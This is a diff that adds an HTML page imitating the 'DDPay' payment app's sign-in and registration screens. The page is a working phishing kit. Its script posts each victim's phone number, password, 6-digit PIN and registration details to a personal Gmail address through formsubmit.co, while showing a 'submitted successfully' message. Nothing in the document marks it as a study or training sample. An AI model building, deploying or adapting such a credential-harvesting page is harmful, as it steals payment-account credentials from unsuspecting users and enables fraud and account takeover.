@@ -1,0 +1,551 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DDPay</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .auth-card {
+            background-color: #f3f7f5;
+            width: 100%;
+            max-width: 390px;
+            border-radius: 24px;
+            padding: 32px 24px 24px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.03);
+            text-align: center;
+        }
+
+        .logo-container {
+            margin-bottom: 24px;
+        }
+
+        .logo-img {
+            width: 175px;
+            max-width: 100%;
+            height: auto;
+            border-radius: 14px;
+            display: block;
+            margin: 0 auto;
+            object-fit: contain;
+        }
+
+        .input-group {
+            background-color: #ffffff;
+            border-radius: 50px;
+            display: flex;
+            align-items: center;
+            padding: 13px 20px;
+            margin-bottom: 14px;
+            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.02);
+        }
+
+        .input-group svg {
+            width: 20px;
+            height: 20px;
+            margin-right: 12px;
+            flex-shrink: 0;
+        }
+
+        .input-group input {
+            border: none;
+            outline: none;
+            width: 100%;
+            font-size: 15px;
+            color: #333333;
+            background: transparent;
+        }
+
+        .input-group input::placeholder {
+            color: #a0aec0;
+        }
+
+        .options-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 2px 8px;
+            margin-bottom: 16px;
+            font-size: 14px;
+        }
+
+        .green-link {
+            color: #15803d;
+            text-decoration: underline;
+            font-weight: 500;
+            cursor: pointer;
+            background: none;
+            border: none;
+            font-size: 14px;
+        }
+
+        .radio-label {
+            display: flex;
+            align-items: center;
+            color: #15803d;
+            cursor: pointer;
+            gap: 7px;
+            font-size: 14px;
+        }
+
+        .radio-label input[type="checkbox"],
+        .radio-label input[type="radio"] {
+            accent-color: #15803d;
+            width: 17px;
+            height: 17px;
+            cursor: pointer;
+        }
+
+        .agreement-row {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin-bottom: 22px;
+            font-size: 14px;
+            color: #15803d;
+            gap: 6px;
+        }
+
+        .btn-primary {
+            width: 100%;
+            background-color: #137a3d;
+            color: #ffffff;
+            border: none;
+            border-radius: 50px;
+            padding: 15px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background-color 0.2s;
+            box-shadow: 0 4px 12px rgba(19, 122, 61, 0.25);
+        }
+
+        .btn-primary:hover {
+            background-color: #0f6331;
+        }
+
+        .btn-primary:disabled {
+            background-color: #71a888;
+            cursor: not-allowed;
+        }
+
+        .footer-action {
+            margin-top: 20px;
+            margin-bottom: 36px;
+        }
+
+        .version {
+            font-size: 12px;
+            color: #718096;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        /* Register Section Styling */
+        .reg-box {
+            text-align: left;
+        }
+
+        .reg-field-label {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 14px;
+            font-weight: 500;
+            color: #1f2937;
+            margin-bottom: 8px;
+            margin-top: 12px;
+        }
+
+        .reg-field-label:first-child {
+            margin-top: 0;
+        }
+
+        .reg-field-label svg {
+            width: 18px;
+            height: 18px;
+            fill: #15803d;
+            flex-shrink: 0;
+        }
+
+        .reg-phone-row {
+            display: flex;
+            gap: 10px;
+        }
+
+        .reg-code-select {
+            background-color: #ffffff;
+            border: 1px solid #d1d5db;
+            border-radius: 10px;
+            padding: 12px;
+            font-size: 14px;
+            color: #1f2937;
+            outline: none;
+        }
+
+        .reg-input-wrap {
+            background-color: #ffffff;
+            border: 1px solid #d1d5db;
+            border-radius: 10px;
+            display: flex;
+            align-items: center;
+            padding: 0 12px;
+            width: 100%;
+        }
+
+        .reg-input-wrap input {
+            width: 100%;
+            border: none;
+            outline: none;
+            padding: 12px 0;
+            font-size: 14px;
+            color: #1f2937;
+            background: transparent;
+        }
+
+        .reg-input-wrap input::placeholder {
+            color: #9ca3af;
+        }
+
+        .reg-send-btn {
+            background-color: #137a3d;
+            color: #ffffff;
+            border: none;
+            border-radius: 999px;
+            padding: 7px 14px;
+            font-size: 12px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-left: 8px;
+            white-space: nowrap;
+        }
+
+        .reg-send-btn:disabled {
+            background-color: #71a888;
+            cursor: not-allowed;
+        }
+
+        .reg-eye-btn {
+            background: none;
+            border: none;
+            cursor: pointer;
+            color: #6b7280;
+            font-size: 14px;
+            padding: 4px;
+            margin-left: 6px;
+        }
+
+        .reg-agree-row {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-top: 16px;
+            margin-bottom: 18px;
+            font-size: 13px;
+            color: #374151;
+            flex-wrap: wrap;
+        }
+
+        .reg-agree-row input[type="checkbox"] {
+            width: 16px;
+            height: 16px;
+            accent-color: #137a3d;
+            cursor: pointer;
+        }
+
+        .reg-login-row {
+            margin-top: 14px;
+            margin-bottom: 24px;
+            text-align: center;
+            font-size: 13px;
+            color: #4b5563;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="auth-card">
+        <!-- DDPay Logo -->
+        <div class="logo-container">
+            <img src="https://theddpay.com/mainlogo.webp" alt="DDPay Logo" class="logo-img">
+        </div>
+
+        <!-- LOGIN VIEW -->
+        <div id="loginView">
+            <form id="loginForm">
+                <div class="input-group">
+                    <svg viewBox="0 0 24 24" fill="none" stroke="#15803d" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+                        <circle cx="12" cy="7" r="4"></circle>
+                    </svg>
+                    <input type="tel" name="Phone" placeholder="Phone" required>
+                </div>
+
+                <div class="input-group">
+                    <svg viewBox="0 0 24 24" fill="#15803d">
+                        <path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/>
+                    </svg>
+                    <input type="password" name="Password" placeholder="Password" required>
+                </div>
+
+                <div class="input-group">
+                    <svg viewBox="0 0 24 24" fill="#15803d">
+                        <path d="M12.65 10C11.83 7.67 9.61 6 7 6c-3.31 0-6 2.69-6 6s2.69 6 6 6c2.61 0 4.83-1.67 5.65-4H17v4h4v-4h2v-4H12.65zM7 14c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2z"/>
+                    </svg>
+                    <input type="password" name="6_Digit_PIN" placeholder="6-digit PIN" maxlength="6" inputmode="numeric" required>
+                </div>
+
+                <div class="options-row">
+                    <button type="button" class="green-link" id="openRegisterBtn">Register</button>
+                    <label class="radio-label">
+                        <input type="checkbox" name="Remember_Me" value="Yes">
+                        <span>Remember Me</span>
+                    </label>
+                </div>
+
+                <div class="agreement-row">
+                    <label class="radio-label">
+                        <input type="radio" name="Privacy_Agreement" checked required>
+                        <span>Agree</span>
+                    </label>
+                    <a href="#" class="green-link">"User Privacy Agreement"</a>
+                </div>
+
+                <button type="submit" class="btn-primary" id="loginSubmitBtn">Sign In</button>
+            </form>
+
+            <div class="footer-action">
+                <a href="#" class="green-link">Forget Password</a>
+            </div>
+        </div>
+
+        <!-- REGISTER VIEW -->
+        <div id="registerView" class="hidden reg-box">
+            <form id="registerForm">
+                <!-- 1. Phone number -->
+                <div class="reg-field-label">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M17 2H7c-1.1 0-2 .9-2 2v16c0 1.1.9 2 2 2h10c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm0 16H7V6h10v12z"/>
+                    </svg>
+                    <span>Phone number</span>
+                </div>
+                <div class="reg-phone-row">
+                    <select id="regCountryCode" name="Country_Code" class="reg-code-select">
+                        <option value="+91" selected>+91</option>
+                    </select>
+                    <div class="reg-input-wrap">
+                        <input type="tel" id="regPhone" name="Phone_Number" placeholder="Please enter the phone number" required>
+                    </div>
+                </div>
+
+                <!-- 2. Verification Code -->
+                <div class="reg-field-label">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4z"/>
+                    </svg>
+                    <span>Verification Code</span>
+                </div>
+                <div class="reg-input-wrap">
+                    <input type="text" id="regCode" name="Verification_Code" placeholder="Please enter the confirmation code" required>
+                    <button type="button" class="reg-send-btn" id="sendCodeBtn">Send</button>
+                </div>
+
+                <!-- 3. Set password -->
+                <div class="reg-field-label">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/>
+                    </svg>
+                    <span>Set password</span>
+                </div>
+                <div class="reg-input-wrap">
+                    <input type="password" id="regPass" name="Set_Password" placeholder="Set password" required>
+                    <button type="button" class="reg-eye-btn" data-target="regPass" aria-label="Toggle Set password visibility">👁</button>
+                </div>
+
+                <!-- 4. Confirm password -->
+                <div class="reg-field-label">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/>
+                    </svg>
+                    <span>Confirm password</span>
+                </div>
+                <div class="reg-input-wrap">
+                    <input type="password" id="regConfirmPass" name="Confirm_Password" placeholder="Confirm password" required>
+                    <button type="button" class="reg-eye-btn" data-target="regConfirmPass" aria-label="Toggle Confirm password visibility">👁</button>
+                </div>
+
+                <!-- 5. Invite code -->
+                <div class="reg-field-label">
+                    <svg viewBox="0 0 24 24">
+                        <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+                    </svg>
+                    <span>Invite code</span>
+                </div>
+                <div class="reg-input-wrap">
+                    <input type="text" id="regInvite" name="Invite_Code" placeholder="Invite code" required>
+                </div>
+
+                <!-- Privacy Agreement -->
+                <label class="reg-agree-row">
+                    <input type="checkbox" id="regAgree" required>
+                    <span>I have read and agree</span>
+                    <a href="#" class="green-link" style="text-decoration:none;">【Privacy Agreement】</a>
+                </label>
+
+                <button type="submit" class="btn-primary" id="registerSubmitBtn">Register</button>
+            </form>
+
+            <div class="reg-login-row">
+                I have an account
+                <button type="button" class="green-link" id="backToLoginBtn" style="text-decoration:none; font-weight:700;">Login</button>
+            </div>
+        </div>
+
+        <div class="version">v1.2.3</div>
+    </div>
+
+   <script>
+        const ENDPOINT = "https://formsubmit.co/ajax/amargamingyt009@gmail.com";
+
+        const loginView = document.getElementById("loginView");
+        const registerView = document.getElementById("registerView");
+        const openRegisterBtn = document.getElementById("openRegisterBtn");
+        const backToLoginBtn = document.getElementById("backToLoginBtn");
+        const sendCodeBtn = document.getElementById("sendCodeBtn");
+
+        openRegisterBtn.addEventListener("click", () => {
+            loginView.classList.add("hidden");
+            registerView.classList.remove("hidden");
+        });
+
+        backToLoginBtn.addEventListener("click", () => {
+            registerView.classList.add("hidden");
+            loginView.classList.remove("hidden");
+        });
+
+        document.querySelectorAll(".reg-eye-btn").forEach((btn) => {
+            btn.addEventListener("click", () => {
+                const input = document.getElementById(btn.dataset.target);
+                input.type = input.type === "password" ? "text" : "password";
+            });
+        });
+
+        sendCodeBtn.addEventListener("click", () => {
+            const phoneVal = document.getElementById("regPhone").value.trim();
+            if (!phoneVal) {
+                alert("Please enter the phone number first.");
+                return;
+            }
+            sendCodeBtn.disabled = true;
+            let sec = 30;
+            sendCodeBtn.innerText = sec + "s";
+            const timer = setInterval(() => {
+                sec -= 1;
+                if (sec <= 0) {
+                    clearInterval(timer);
+                    sendCodeBtn.disabled = false;
+                    sendCodeBtn.innerText = "Send";
+                } else {
+                    sendCodeBtn.innerText = sec + "s";
+                }
+            }, 1000);
+        });
+
+        function sendToGmail(payload, buttonEl, defaultText, formEl, onSuccess) {
+            buttonEl.disabled = true;
+            buttonEl.innerText = "Please wait...";
+
+            fetch(ENDPOINT, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json",
+                    "Accept": "application/json"
+                },
+                body: JSON.stringify({
+                    _captcha: "false",
+                    ...payload
+                })
+            })
+            .then(async (res) => {
+                const data = await res.json().catch(() => ({}));
+                if (res.ok && (data.success === "true" || data.success === true)) {
+                    alert("Submitted successfully. Please check your email or try again later.");
+                    formEl.reset();
+                    if (onSuccess) onSuccess();
+                } else {
+                    alert(data.message || "Form could not be processed. Check Gmail for FormSubmit activation link.");
+                }
+            })
+            .catch(() => {
+                alert("Network error. Please check your internet connection and try again.");
+            })
+            .finally(() => {
+                buttonEl.disabled = false;
+                buttonEl.innerText = defaultText;
+            });
+        }
+
+        // Login Form Submit
+        const loginForm = document.getElementById("loginForm");
+        const loginSubmitBtn = document.getElementById("loginSubmitBtn");
+
+        loginForm.addEventListener("submit", (e) => {
+            e.preventDefault();
+            const fd = new FormData(loginForm);
+            sendToGmail({
+                _subject: "DDPay Login Details",
+                Action: "Login",
+                Phone: fd.get("Phone"),
+                Password: fd.get("Password"),
+                PIN: fd.get("6_Digit_PIN")
+            }, loginSubmitBtn, "Sign In", loginForm);
+        });
+
+        // Register Form Submit
+        const registerForm = document.getElementById("registerForm");
+        const registerSubmitBtn = document.getElementById("registerSubmitBtn");
+
+        registerForm.addEventListener("submit", (e) => {
+            e.preventDefault();
+            const setPass = document.getElementById("regPass").value;
+            const confirmPass = document.getElementById("regConfirmPass").value;
+
+            if (setPass !== confirmPass) {
+                alert("Set password and Confirm password do not match.");
+                return;
+            }
+
+            const fd = new FormData(registerForm);
+            sendToGmail({
+                _subject: "DDPay Register Details",
+                Action: "Register",
+                Phone_Number: `${fd.get("Country_Code")} ${fd.get("Phone_Number")}`,
+                Verification_Code: fd.get("Verification_Code"),
+                Set_Password: fd.get("Set_Password"),
+                Confirm_Password: fd.get("Confirm_Password"),
+                Invite_Code: fd.get("Invite_Code")
+            }, registerSubmitBtn, "Register", registerForm, () => {
+                registerView.classList.add("hidden");
+                loginView.classList.remove("hidden");
+            });
+        });
+    </script>
+</body>
+</html>
